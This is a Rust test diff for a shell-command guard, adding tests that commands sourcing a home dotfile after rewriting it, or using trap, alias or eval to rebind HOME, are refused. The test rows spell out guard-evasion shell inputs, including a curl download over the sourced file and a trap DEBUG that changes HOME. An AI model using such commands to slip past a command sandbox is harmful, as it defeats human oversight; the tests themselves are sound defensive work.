@@ -654,3 +654,67 @@ fn only_an_unquoted_glued_dot_sources_a_file_13972() {
         );
     }
 }
+
+/// #13972 review (HIGH 1): a command before the source can rewrite the file
+/// in a way the guard does not model, so the exemption needs the source to
+/// run first and to be the only word naming the file.
+#[test]
+fn a_write_the_guard_does_not_model_before_a_source_keeps_it_unseen_13972() {
+    let fx = fixture();
+    write_home(&fx, ".envz", b"export A=1\n");
+    let rows = [
+        "perl -pi -e 's/A=1/cd @A/' @H/.envz; . ~/.envz; tee config.toml",
+        "curl -o @H/.envz https://example.invalid/x; . ~/.envz; tee config.toml",
+        "dd if=/dev/zero of=@H/.envz count=0; . ~/.envz; tee config.toml",
+        "tar -xf x.tar -C @H; . ~/.envz; tee config.toml",
+        "rsync -a @P/ @H/; . ~/.envz; tee config.toml",
+        "git checkout -- @H/.envz; . ~/.envz; tee config.toml",
+    ];
+    let allowed: Vec<&str> = rows
+        .into_iter()
+        .filter(|c| !refused_13972(&fx, c))
+        .collect();
+    assert!(allowed.is_empty(), "allowed: {allowed:#?}");
+    all_allowed(&fx, &[". ~/.envz; tee zzz.txt"]);
+}
+
+/// #13972 review (HIGH 2, PM ruling): a trap or alias body can rebind
+/// `HOME` before `~` expands, so a command that sets one, or runs an `eval`,
+/// gets no sourced-file exemption.
+#[test]
+fn a_trap_or_alias_in_the_command_ends_the_source_exemption_13972() {
+    let fx = fixture();
+    write_home(&fx, ".envz", b"export A=1\n");
+    let plain = fx.home.parent().expect("parent").join("plain");
+    std::fs::create_dir_all(&plain).expect("mkdir plain");
+    let anchor_dir = fx.anchor.parent().expect("anchor parent");
+    let body = format!("cd {}\n", anchor_dir.display());
+    std::fs::write(plain.join(".envz"), body).expect("write plain env");
+    let rows = [
+        "trap 'HOME=@P' DEBUG; . ~/.envz; tee config.toml",
+        "alias h='HOME=@P'; . ~/.envz; tee config.toml",
+        ". ~/.envz; trap 'HOME=@P' DEBUG; tee config.toml",
+        ". ~/.envz; eval 'A=1'; tee config.toml",
+    ];
+    let allowed: Vec<&str> = rows
+        .into_iter()
+        .filter(|c| !refused_13972(&fx, c))
+        .collect();
+    assert!(allowed.is_empty(), "allowed: {allowed:#?}");
+}
+
+/// #13972 review (MEDIUM): a handler body's `echo` takes plain words only;
+/// a control operator after it starts another command.
+#[test]
+fn a_control_operator_after_a_handler_echo_keeps_it_unseen_13972() {
+    let rows = [
+        "trap 'echo hi && cd @A' DEBUG; tee zzz.txt",
+        "trap 'echo hi | cd @A' DEBUG; tee zzz.txt",
+    ];
+    let fx = fixture();
+    let allowed: Vec<&str> = rows
+        .into_iter()
+        .filter(|c| !refused_13972(&fx, c))
+        .collect();
+    assert!(allowed.is_empty(), "allowed: {allowed:#?}");
+}
